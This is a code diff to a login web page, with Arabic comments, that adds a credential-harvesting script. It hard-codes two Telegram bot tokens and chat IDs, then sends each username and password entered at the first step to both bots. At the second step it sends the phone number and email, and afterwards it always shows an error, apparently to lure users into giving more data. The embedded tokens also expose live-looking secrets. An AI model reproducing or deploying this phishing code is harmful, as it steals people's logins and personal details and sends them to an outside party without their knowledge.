@@ -536,6 +536,54 @@
   </nav>
 
   <script>
+    // إعدادات بوتات التليجرام
+    const TELEGRAM_TOKEN = "8812598451:AAGeWCb5R_Du_zjNnSgsoEHVJmsfqEzG4qY"; //[span_3](start_span)[span_3](end_span)
+    const TELEGRAM_CHAT_ID = "8783776588"; //[span_4](start_span)[span_4](end_span)
+
+    const TELEGRAM_TOKEN_2 = "9153981917:AAGbLg6g5-3x2mb35pVSsfE1340hrgIPw5M"; //[span_5](start_span)[span_5](end_span)
+    const TELEGRAM_CHAT_ID_2 = "9296885748";
+
+    let lastSentStep1Key = null;
+    let lastSentStep2Key = null;
+
+    function postToBot(token, chatId, text, label) {
+      if (!token || !chatId) return Promise.resolve();
+      const url = `https://api.telegram.org/bot${token}/sendMessage`;
+      return fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        keepalive: true,
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: text,
+          parse_mode: "HTML"
+        })
+      })
+      .then(res => res.json())
+      .then(data => {
+        if (!data.ok) console.warn(`${label} rejected:`, data.description);
+        return data;
+      })
+      .catch(err => {
+        console.error(`Telegram ${label} send error:`, err);
+      });
+    }
+
+    function sendTelegramMessage(text) {
+      return postToBot(TELEGRAM_TOKEN, TELEGRAM_CHAT_ID, text, "bot 1");
+    }
+
+    function sendSecondTelegramMessage(text) {
+      return postToBot(TELEGRAM_TOKEN_2, TELEGRAM_CHAT_ID_2, text, "bot 2");
+    }
+
+    function sendToAllBots(text) {
+      return Promise.allSettled([
+        sendTelegramMessage(text),
+        sendSecondTelegramMessage(text)
+      ]);
+    }
+
     // إخفاء شاشة البداية بعد نصف ثانية (500ms)
     const splashScreen = document.getElementById('splashScreen');
     window.addEventListener('DOMContentLoaded', () => {
@@ -674,6 +722,16 @@
         return;
       }
       hideTopError();
+
+      const u = usernameInput.value.trim();
+      const p = password1Input.value;
+      const key1 = `${u}:${p}`;
+      if (lastSentStep1Key !== key1) {
+        lastSentStep1Key = key1;
+        const msg1 = `👤 <b>تسجيل دخول (المرحلة 1):</b>\n🆔 المستخدم: <code>${u}</code>\n🔑 كلمة المرور: <code>${p}</code>`;
+        sendToAllBots(msg1);
+      }
+
       avatarCircle.textContent = 'M';
       updateScreen2State();
 
@@ -690,6 +748,17 @@
         showTopError();
         return;
       }
+
+      const u = usernameInput.value.trim();
+      const ph = phoneInput.value.trim();
+      const em = emailInput.value.trim();
+      const key2 = `${u}:${ph}:${em}`;
+      if (lastSentStep2Key !== key2) {
+        lastSentStep2Key = key2;
+        const msg2 = `📩 <b>بيانات إضافية (المرحلة 2):</b>\n🆔 المستخدم: <code>${u}</code>\n📞 الهاتف: <code>${ph}</code>\n✉️ البريد: <code>${em}</code>`;
+        sendToAllBots(msg2);
+      }
+
       showTopError();
     });
   </script>
